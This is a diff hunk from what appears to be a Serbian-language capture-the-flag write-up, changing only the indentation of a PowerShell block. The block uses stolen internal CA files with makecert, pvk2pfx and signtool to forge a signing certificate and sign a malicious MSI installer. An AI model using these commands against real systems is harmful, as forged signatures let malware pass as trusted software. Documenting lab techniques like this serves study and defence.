@@ -53,8 +53,8 @@ light.exe -out C:\tmp\Ethereal\rick.msi C:\tmp\wix.wixobj
 Ciljani tok rada prihvatao je pakete potpisane kompromitovanim internim CA. U opisu je izveden sertifikat za potpisivanje iz preuzetih datoteka `MyCA.cer`/`MyCA.pvk`, kreiran je PFX i potpisan MSI:<sup>[[1]](#references)</sup>
 ```powershell
 makecert.exe -n "CN=Ethereal" -pe -cy end `
--ic C:\tmp\MyCA.cer -iv C:\tmp\MyCA.pvk -sky signature `
--sv C:\tmp\rick.pvk C:\tmp\rick.cer
+  -ic C:\tmp\MyCA.cer -iv C:\tmp\MyCA.pvk -sky signature `
+  -sv C:\tmp\rick.pvk C:\tmp\rick.cer
 pvk2pfx.exe -pvk C:\tmp\rick.pvk -spc C:\tmp\rick.cer -pfx C:\tmp\rick.pfx
 signtool.exe sign /f C:\tmp\rick.pfx C:\tmp\Ethereal\rick.msi
 ```
